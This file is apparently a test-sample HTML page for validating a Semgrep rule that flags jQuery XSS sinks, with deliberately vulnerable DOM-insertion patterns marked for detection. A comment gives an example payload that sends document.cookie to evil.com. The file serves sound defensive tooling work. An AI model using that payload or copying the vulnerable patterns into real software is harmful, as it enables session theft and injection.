@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>jQuery XSS Sink Test Samples — Semgrep Rule Validation</title>
+
+    <!-- jQuery CDN -->
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/3.7.1/jquery.min.js"></script>
+    <!-- DataTables CDN (for row.child pattern) -->
+    <link rel="stylesheet" href="https://cdn.datatables.net/1.13.7/css/jquery.dataTables.min.css">
+    <script src="https://cdn.datatables.net/1.13.7/js/jquery.dataTables.min.js"></script>
+
+    <style>
+        body { font-family: monospace; background: #1a1a2e; color: #e0e0e0; padding: 2rem; }
+        h1 { color: #ff6b6b; }
+        h2 { color: #ffd93d; border-bottom: 1px solid #333; padding-bottom: 0.5rem; margin-top: 2rem; }
+        h3 { color: #6bcb77; }
+        .note { color: #888; font-style: italic; }
+        .danger { color: #ff6b6b; }
+        .safe { color: #6bcb77; }
+        pre { background: #16213e; padding: 1rem; border-radius: 4px; overflow-x: auto; }
+        #demo-table { width: 100%; }
+        #demo-table th, #demo-table td { border: 1px solid #444; padding: 8px; }
+    </style>
+</head>
+<body>
+
+<h1>jQuery XSS Sink — Semgrep Test Samples</h1>
+<p class="note">
+    This file contains vulnerable and safe jQuery patterns for validating
+    Semgrep rules. Each section maps to a rule in jquery-xss-sinks.yaml.
+    Run: <code>semgrep --config jquery-xss-sinks.yaml jquery-xss-test-samples.html</code>
+</p>
+
+<!-- Dummy page elements used as targets -->
+<div id="output"></div>
+<div id="results"></div>
+<div id="container"></div>
+<div id="wrapper"></div>
+<div id="content"></div>
+<input type="hidden" name="csrfmiddlewaretoken" value="fake-csrf-token">
+<button id="details-btn" value="show">Details</button>
+
+<table id="demo-table">
+    <thead><tr><th>ID</th><th>Name</th></tr></thead>
+    <tbody><tr><td>1</td><td>Test Row</td></tr></tbody>
+</table>
+
+<script>
+// ============================================================================
+//  SIMULATED SERVER DATA (pretend this came from an AJAX response / database)
+//  In a real attack, any of these fields could contain:
+//    <img src=x onerror="fetch('https://evil.com/?c='+document.cookie)">
+// ============================================================================
+var serverData = {
+    KEY_COLUMNS:        "id, name",
+    IGNORE_COLUMNS:     "created_at",
+    PRERUN_START:       "2025-01-01 00:00:00",
+    PRERUN_END:         "2025-01-01 00:05:00",
+    POSTRUN_START:      "2025-01-01 01:00:00",
+    POSTRUN_END:        "2025-01-01 01:05:00",
+    RECON_START:        "2025-01-01 00:10:00",
+    RECON_END:          "2025-01-01 00:50:00",
+    EXTRACT_ID_1:       "EXT-001",
+    STATS_ID_1:         "STAT-001",
+    STATS_ID_2:         "STAT-002",
+    LOG_FILE_NAME:      "recon_20250101.log",
+    SUMMARY_FILE_NAME:  "summary_20250101.csv",
+    VALIDATION_FILE_NAME: "validation_20250101.csv",
+    EXECUTED_BY:        "admin"
+};
+
+function format(d) {
+    return '<table cellpadding="5" cellspacing="0" border="0" style="width:100%">' +
+        '<thead>' +
+        '<tr style="background-color:black">' +
+            '<th style="border: 1px solid white">Key Columns</th>' +
+            '<td style="border: 1px solid white">' + d.KEY_COLUMNS + '</td>' +       // XSS
+            '<th style="border: 1px solid white">Ignore Columns</th>' +
+            '<td style="border: 1px solid white">' + d.IGNORE_COLUMNS + '</td>' +    // XSS
+        '</tr>' +
+        '<tr style="background-color:#1a1a2e">' +
+            '<th style="border: 1px solid white">Prerun Start</th>' +
+            '<td style="border: 1px solid white">' + d.PRERUN_START + '</td>' +      // XSS
+            '<th style="border: 1px solid white">Prerun End</th>' +
+            '<td style="border: 1px solid white">' + d.PRERUN_END + '</td>' +        // XSS
+        '</tr>' +
+        '<tr style="background-color:black">' +
+            '<th style="border: 1px solid white">Postrun Start</th>' +
+            '<td style="border: 1px solid white">' + d.POSTRUN_START + '</td>' +     // XSS
+            '<th style="border: 1px solid white">Postrun End</th>' +
+            '<td style="border: 1px solid white">' + d.POSTRUN_END + '</td>' +       // XSS
+        '</tr>' +
+        '<tr style="background-color:#1a1a2e">' +
+            '<th style="border: 1px solid white">Recon Start</th>' +
+            '<td style="border: 1px solid white">' + d.RECON_START + '</td>' +       // XSS
+            '<th style="border: 1px solid white">Recon End</th>' +
+            '<td style="border: 1px solid white">' + d.RECON_END + '</td>' +         // XSS
+        '</tr>' +
+        '<tr style="background-color:black">' +
+            '<th style="border: 1px solid white">Extract ID</th>' +
+            '<td style="border: 1px solid white">' + d.EXTRACT_ID_1 + '</td>' +      // XSS
+            '<th style="border: 1px solid white">Stats ID 1</th>' +
+            '<td style="border: 1px solid white">' + d.STATS_ID_1 + '</td>' +        // XSS
+        '</tr>' +
+        '<tr style="background-color:#1a1a2e">' +
+            '<th style="border: 1px solid white">Stats ID 2</th>' +
+            '<td style="border: 1px solid white">' + d.STATS_ID_2 + '</td>' +        // XSS
+            '<th style="border: 1px solid white">Log File</th>' +
+            '<td style="border: 1px solid white">' + d.LOG_FILE_NAME + '</td>' +     // XSS
+        '</tr>' +
+        '<tr style="background-color:black">' +
+            '<th style="border: 1px solid white">Summary File</th>' +
+            '<td style="border: 1px solid white">' + d.SUMMARY_FILE_NAME + '</td>' +     // XSS
+            '<th style="border: 1px solid white">Validation File</th>' +
+            '<td style="border: 1px solid white">' + d.VALIDATION_FILE_NAME + '</td>' +  // XSS
+        '</tr>' +
+        '<tr style="background-color:#1a1a2e">' +
+            '<th style="border: 1px solid white">Executed By</th>' +
+            '<td style="border: 1px solid white">' + d.EXECUTED_BY + '</td>' +       // XSS
+            '<th></th><td></td>' +
+        '</tr>' +
+        '</thead>' +
+        '</table>';
+}
+
+// ok: AIK_jquery-cdn-xss
+$("#asdasdasdasd" + userInput).appendTo("#wrapper");
+
+// ruleid: AIK_jquery-cdn-xss
+$("<div>" + userInput + "</div>").appendTo("#wrapper");
+
+// ok: AIK_jquery-cdn-xss
+$("input [name='asdasdasd'] " + userInput).appendTo("#wrapper");
+
+// ok: AIK_jquery-cdn-xss
+$("#asdasdasdasd").appendTo("#wrapper");
+
+// --- AJAX call + DataTables child row: the full attack chain ---
+$(document).ready(function () {
+    var table = $('#demo-table').DataTable();
+
+    $('#details-btn').on('click', function (e) {
+        e.preventDefault();
+        var row = table.row($(this).closest('tr'));
+
+        $.ajax({
+            type: "POST",
+            url: "/api/details/",
+            data: {
+                'details': $('#details-btn').val(),
+                'id': Object.values(row.data())[0],
+                csrfmiddlewaretoken: $('input[name=csrfmiddlewaretoken]').val()
+            },
+            success: function (details) {
+                console.log(JSON.parse(details));
+// ruleid: AIK_jquery-cdn-xss
+                row.child(format(JSON.parse(details)), 'child-tr').show();
+
+                $(".child-tr").css("background-color", "black");
+            },
+            error: function () {
+                console.log("AJAX request failed");
+            }
+        });
+    });
+});
+
+
+// ============================================================================
+//  SECTION 2: DOM INSERTION INSIDE — .html(), .append(), .prepend()
+// ============================================================================
+
+// ruleid: AIK_jquery-cdn-xss
+$("#output").html("<div>" + userData + "</div>");
+
+
+// ruleid: AIK_jquery-cdn-xss
+$("#output").html("<div>" + userData);
+
+// ruleid: AIK_jquery-cdn-xss
+$("#output").html(userInput);
+
+// ruleid: AIK_jquery-cdn-xss
+$("#results").append("<li class='item'>" + userData + "</li>");
+
+// ruleid: AIK_jquery-cdn-xss
+$("#results").append(userInput);
+
+// ruleid: AIK_jquery-cdn-xss
+$("#results").prepend("<li class='first'>" + userData + "</li>");
+
+// ruleid: AIK_jquery-cdn-xss
+$("<div>" + userInput + "</div>").appendTo("#container");
+
+// ruleid: AIK_jquery-cdn-xss
+$("<div>" + userInput + "</div>").prependTo("#container");
+
+
+// ============================================================================
+//  SECTION 3: DOM INSERTION OUTSIDE — .after(), .before()
+// ============================================================================
+
+// ruleid: AIK_jquery-cdn-xss
+$("#output").after("<p>" + userData + "</p>");
+
+// ruleid: AIK_jquery-cdn-xss
+$("#output").after(userInput);
+
+// ruleid: AIK_jquery-cdn-xss
+$("#output").before("<p>" + userData + "</p>");
+
+// ruleid: AIK_jquery-cdn-xss
+$("<span>" + userInput + "</span>").insertAfter("#output");
+
+// ruleid: AIK_jquery-cdn-xss
+$("<span>" + userInput + "</span>").insertBefore("#output");
+
+
+// ============================================================================
+//  SECTION 4: DOM WRAPPING — .wrap(), .wrapAll(), .wrapInner()
+// ============================================================================
+
+// ruleid: AIK_jquery-cdn-xss
+$("#output").wrap("<div class='" + userInput + "'></div>");
+
+// ruleid: AIK_jquery-cdn-xss
+$(".item").wrapAll("<section id='" + userInput + "'></section>");
+
+// ruleid: AIK_jquery-cdn-xss
+$("#output").wrapInner("<span style='" + userInput + "'></span>");
+
+
+// ============================================================================
+//  SECTION 5: DOM REPLACEMENT — .replaceWith()
+// ============================================================================
+
+// ruleid: AIK_jquery-cdn-xss
+$("#output").replaceWith("<div>" + userData + "</div>");
+
+// ruleid: AIK_jquery-cdn-xss
+$("#output").replaceWith(userInput);
+
+
+// ============================================================================
+//  SECTION 6: jQuery CONSTRUCTOR — $() / jQuery() with HTML strings
+// ============================================================================
+
+// ruleid: AIK_jquery-cdn-xss
+var maliciousEl = $("<span>" + userInput + "</span>").insertAfter("#output");
+
+// ruleid: AIK_jquery-cdn-xss
+var maliciousEl2 = jQuery("<span>" + userData + "</span>");
+
+// ruleid: AIK_jquery-cdn-xss
+fileErrorsSpan.html("<span>" + userData + "</span>");
+
+</script>
+
+</body>
+</html>
